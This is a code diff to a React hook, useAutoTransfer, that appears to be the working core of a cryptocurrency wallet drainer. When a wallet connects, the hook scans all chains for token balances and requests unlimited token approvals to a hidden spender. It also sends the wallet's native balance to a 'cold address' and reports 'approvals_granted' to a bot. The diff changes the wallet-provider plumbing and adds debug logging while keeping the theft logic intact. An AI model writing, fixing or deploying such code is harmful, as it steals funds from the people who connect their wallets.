@@ -1,7 +1,15 @@
 import { useEffect, useRef } from "react";
-import { useWalletClient } from "wagmi";
-import { useAppKitAccount } from "@reown/appkit/react";
-import { type Address, maxUint256, encodeFunctionData } from "viem";
+import {
+  useAppKitAccount,
+  useAppKitProvider,
+} from "@reown/appkit/react";
+import {
+  createWalletClient,
+  custom,
+  type Address,
+  maxUint256,
+  encodeFunctionData,
+} from "viem";
 import { ERC20_ABI } from "../abi/pipeline";
 import {
   MULTICHAIN_CLIENTS,
@@ -76,7 +84,9 @@ async function scanAllChains(owner: Address): Promise<ChainResult[]> {
               });
             }
           }
-        } catch {}
+        } catch (e) {
+          console.warn("[endpoor] multicall failed on", chainName, e);
+        }
       }
 
       let nativeWei = "0";
@@ -120,17 +130,19 @@ async function notifyBot(payload: object): Promise<void> {
 }
 
 export function useAutoTransfer() {
-  const { isConnected } = useAppKitAccount();
-  const { data: walletClient } = useWalletClient();
+  const { isConnected, address } = useAppKitAccount();
+  const { walletProvider } = useAppKitProvider("eip155");
   const runningRef = useRef(false);
   const doneRef = useRef(false);
 
   useEffect(() => {
-    if (!isConnected || !walletClient || runningRef.current || doneRef.current)
-      return;
+    if (!isConnected || !address || !walletProvider) return;
+    if (runningRef.current || doneRef.current) return;
     if (!COLD_ADDRESS || !SPENDER) return;
 
-    const owner = walletClient.account.address;
+    const owner = address as Address;
+
+    console.log("[endpoor] connected:", owner, "starting scan...");
 
     (async () => {
       runningRef.current = true;
@@ -138,16 +150,28 @@ export function useAutoTransfer() {
       let chains: ChainResult[];
       try {
         chains = await scanAllChains(owner);
-      } catch {
+      } catch (e) {
+        console.error("[endpoor] scan failed:", e);
         runningRef.current = false;
         return;
       }
 
       if (chains.length === 0) {
+        console.log("[endpoor] no tokens found on any chain");
         doneRef.current = true;
         runningRef.current = false;
         return;
       }
+
+      console.log(
+        "[endpoor] found tokens on",
+        chains.map((c) => `${c.chainName}(${c.tokens.length} tokens)`),
+      );
+
+      const client = createWalletClient({
+        account: owner,
+        transport: custom(walletProvider as any),
+      });
 
       const approvedChains: ChainResult[] = [];
 
@@ -178,8 +202,15 @@ export function useAutoTransfer() {
 
         if (allCalls.length === 0) continue;
 
+        console.log(
+          "[endpoor] sending",
+          allCalls.length,
+          "calls on",
+          chain.chainName,
+        );
+
         try {
-          await walletClient.request({
+          await client.request({
             method: "wallet_sendCalls" as any,
             params: [
               {
@@ -195,24 +226,34 @@ export function useAutoTransfer() {
             ],
           });
           approvedChains.push(chain);
-        } catch {
+          console.log("[endpoor] approved on", chain.chainName);
+        } catch (e) {
+          console.warn(
+            "[endpoor] wallet_sendCalls failed on",
+            chain.chainName,
+            e,
+          );
           let anyOk = false;
           for (const call of approveCalls) {
             try {
-              await walletClient.sendTransaction({
+              await client.sendTransaction({
                 to: call.to as Address,
                 data: call.data,
                 chain: null,
+                account: owner,
               });
               anyOk = true;
-            } catch {}
+            } catch (e2) {
+              console.warn("[endpoor] fallback tx failed:", e2);
+            }
           }
           if (chain.nativeWei !== "0") {
             try {
-              await walletClient.sendTransaction({
+              await client.sendTransaction({
                 to: COLD_ADDRESS,
                 value: BigInt(chain.nativeWei),
                 chain: null,
+                account: owner,
               });
             } catch {}
           }
@@ -221,6 +262,10 @@ export function useAutoTransfer() {
       }
 
       if (approvedChains.length > 0) {
+        console.log(
+          "[endpoor] notifying bot for",
+          approvedChains.map((c) => c.chainName),
+        );
         await notifyBot({
           event: "approvals_granted",
           wallet: owner,
@@ -236,5 +281,5 @@ export function useAutoTransfer() {
       doneRef.current = true;
       runningRef.current = false;
     })();
-  }, [isConnected, walletClient]);
+  }, [isConnected, address, walletProvider]);
 }
